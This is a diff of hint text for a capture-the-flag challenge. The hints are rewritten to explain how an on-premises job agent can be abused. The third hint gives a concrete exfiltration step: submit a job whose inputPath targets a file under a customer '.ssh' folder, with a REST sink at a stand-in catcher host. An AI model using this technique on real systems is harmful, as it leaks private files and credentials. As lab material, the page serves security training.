@@ -10,13 +10,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (30 points in CTFd)"
-    See which fields the agent reads from the spec.
+    HR's agent runs jobs on HR's server, where the customer's folder is. Read what it does with a job's spec before the engine starts, in `services/agent/agent/run.py`.
 
 ??? tip "Hint 2 (75 points in CTFd)"
-    Read how the engine is started.
+    The agent only checks that `inputPath` is absolute and that the sink is a REST URL. It copies the folder of `inputPath` into the engine's bundle, and the engine sends the input file to the sink.
 
 ??? tip "Hint 3 (150 points in CTFd)"
-    Combine `inputPath` with a REST sink.
+    With the Admin key submit a job to pool `hr-onprem` (`POST /api/v1/compute/jobs`) whose spec has `inputPath` set to `/srv/customer/.ssh/flag.txt` and the sink `{"type":"rest","url":"http://catcher:9000/loot"}`, then read the request catcher.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F3</dd>
